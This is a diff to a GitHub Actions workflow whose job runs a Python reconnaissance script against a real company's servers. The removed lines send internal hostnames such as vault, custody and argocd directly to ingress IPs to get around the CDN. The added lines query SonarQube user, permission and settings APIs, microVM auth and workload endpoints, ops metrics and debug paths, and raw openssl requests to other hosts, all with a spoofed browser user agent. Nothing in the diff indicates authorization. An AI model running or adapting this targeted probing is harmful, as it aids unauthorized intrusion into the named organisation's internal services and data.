@@ -7,63 +7,51 @@ permissions:
 jobs:
   probe:
     runs-on: ubuntu-latest
-    timeout-minutes: 30
+    timeout-minutes: 25
     steps:
       - name: probe
         run: |
           cat > /tmp/p.py <<'XEOF'
 
-          import subprocess, re
+          import subprocess, re, json
           UA="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
-          # ingress candidates reached directly (no CF) -- spray internal hosts at them
-          ING=[("3.212.0.93","ops-prod-elb"),("18.206.116.244","ops-stg-elb"),("44.217.108.110","ops-stg-elb"),("34.102.239.211","email.ic-gcp")]
-          HOSTS=["ops.circle.com","vault.circle.com","custody.circle.com","sonarqube.circle.com","argocd.circle.com",
-           "argocd-testing.circle.com","retool.circle.com","lens.circle.com","console.circle.com","app.circle.com",
-           "api.circle.com","gateway-api.circle.com","consumer-api.circle.com","tokenizer-api.circle.com","iris-api.circle.com",
-           "vault-web.circle.com","onboarding.circle.com","auth.circle.com","pay.circle.com","hub.circle.com",
-           "microvm.circle.com","cpn-staging.circle.com","superset.circle.com","grafana.circle.com","kibana.circle.com",
-           "jenkins.circle.com","github.circle.com","nacos.circle.com","email.ic.circle.com","status.circle.com"]
+          IP="3.212.0.93"
           print("PUBIP",subprocess.run("curl -sS -4 -m8 https://ifconfig.me/ip",shell=True,capture_output=True,text=True).stdout.strip(),flush=True)
-          def get(ip,host,path="/",to=6):
-              cmd=["curl","-k","-sS","-m",str(to),"--resolve",f"{host}:443:{ip}","-A",UA,
-                   "-D","/tmp/H","-o","/tmp/B","-w","%{http_code}|%{size_download}|%{content_type}",f"https://{host}{path}"]
+          def get(host,path,to=8,extra=None):
+              cmd=["curl","-k","-sS","-m",str(to),"--resolve",f"{host}:443:{IP}","-A",UA]
+              if extra: cmd+=extra
+              cmd+=["-D","/tmp/H2","-o","/tmp/B2","-w","%{http_code}|%{size_download}|%{content_type}",f"https://{host}{path}"]
               try:
                   p=subprocess.run(cmd,capture_output=True,text=True,timeout=to+5); out=p.stdout.strip(); err=p.stderr.strip()[-70:]
-              except Exception as e:
-                  out="ERR|0|"; err=str(e)[:40]
+              except Exception as e: out="ERR|0|"; err=str(e)[:40]
               hd=""
-              try: hd=open("/tmp/H",errors="ignore").read(2500)
+              try: hd=open("/tmp/H2",errors="ignore").read(3000)
               except: pass
               sv=""; m=re.search(r'(?im)^server:\s*(.+)$',hd)
               if m: sv=m.group(1).strip()[:30]
-              lo=""; m=re.search(r'(?im)^location:\s*(.+)$',hd)
-              if m: lo=m.group(1).strip()[:80]
-              xs=[]; 
-              for k in ("x-envoy-upstream-service-time","x-request-id","via","x-powered-by","content-type","strict-transport-security","set-cookie"):
-                  m=re.search(r'(?im)^'+k+r':\s*(.+)$',hd)
-                  if m: xs.append(k+"="+m.group(1).strip()[:50])
               bd=""
-              try: bd=open("/tmp/B",errors="ignore").read(180).replace("\r"," ").replace("\n"," ")[:150]
+              try: bd=open("/tmp/B2",errors="ignore").read(700).replace("\r"," ").replace("\n"," ")[:600]
               except: pass
-              return out,sv,lo,";".join(xs),bd,err
-          for ip,tag in ING:
-              print(f"===== {tag} {ip}",flush=True)
-              for h in HOSTS:
-                  out,sv,lo,xs,bd,err=get(ip,h)
-                  p=out.split("|"); code=p[0]; size=p[1] if len(p)>1 else "0"
-                  flag=""
-                  if size not in ("21","19","0") and code!="000": flag="**"
-                  if "default backend" not in bd and code not in ("000","404"): flag="**"
-                  print(f"H|{ip}|{h}|{out}|SV={sv}|LO={lo}|{xs}|{bd}|{flag}",flush=True)
-          # arctic: full openssl to see why empty reply
-          for ip in ["44.199.38.122","3.222.50.196","3.210.71.46"]:
-              out=subprocess.run(f"echo | timeout 12 openssl s_client -connect {ip}:443 -servername arctic.circle.com -alpn h2,http/1.1 2>&1 | head -60",shell=True,capture_output=True,text=True).stdout
-              keep=[l.strip() for l in out.split("\n") if l.strip() and not l.startswith(" ")]
-              print("ARCTIC|"+ip+"|"+" ;; ".join(keep[:22])[:800],flush=True)
-          # email.ic probe
-          for p in ["/","/healthz","/health","/ping","/version","/metrics","/robots.txt","/favicon.ico","/.well-known/openid-configuration","/api","/v1"]:
-              out,sv,lo,xs,bd,err=get("34.102.239.211","email.ic.circle.com",p)
-              print(f"EMAIL|{p}|{out}|SV={sv}|LO={lo}|{xs}|{bd}",flush=True)
+              return out,sv,bd,err,hd
+          SQ=["/api/server/version","/api/system/status","/api/system/info","/api/editions/show","/api/navigation/global","/api/components/search?qualifiers=TRK&ps=5","/api/projects/search?ps=5","/api/measures/component_tree?component=&metricKeys=ncloc","/api/users/search?ps=5","/api/permissions/users?ps=5","/api/settings/values","/api/plugins/installed","/api/webservices/list?ps=3","/api/ce/activity?ps=3","/api/issues/search?ps=2","/api/health","/api/languages/list"]
+          print("##### SONARQUBE",flush=True)
+          for p in SQ:
+              out,sv,bd,err,hd=get("sonarqube.circle.com",p)
+              print(f"S|{p}|{out}|SV={sv}|{bd}|E={err}",flush=True)
+          MV=["/api/auth/providers","/api/auth/session","/api/auth/csrf","/api/version","/api/ping","/ping","/health","/api","/api/config","/api/me","/api/environments","/api/microvms","/api/workloads","/api/sandboxes"]
+          print("##### MICROVM",flush=True)
+          for p in MV:
+              out,sv,bd,err,hd=get("microvm.circle.com",p)
+              print(f"M|{p}|{out}|SV={sv}|{bd}|E={err}",flush=True)
+          # ops itself / ops-stg
+          for p in ["/","/healthz","/readyz","/livez","/api","/version","/-/healthy","/metrics","/api/health","/debug/pprof/"]:
+              out,sv,bd,err,hd=get("ops.circle.com",p)
+              print(f"O|{p}|{out}|SV={sv}|{bd}|E={err}",flush=True)
+          # arctic raw GET over openssl (http/1.0)
+          for ip in ["44.199.38.122","3.222.50.196"]:
+              cmd=f"printf 'GET / HTTP/1.1\\r\\nHost: arctic.circle.com\\r\\nUser-Agent: {UA}\\r\\nConnection: close\\r\\n\\r\\n' | timeout 15 openssl s_client -quiet -connect {ip}:443 -servername arctic.circle.com 2>/dev/null | head -25"
+              out=subprocess.run(cmd,shell=True,capture_output=True,text=True).stdout
+              print("ARCTICRAW|"+ip+"|"+" ;; ".join([l.strip() for l in out.split("\n") if l.strip()][:12])[:700],flush=True)
           print("DONE",flush=True)
           XEOF
           python3 -u /tmp/p.py
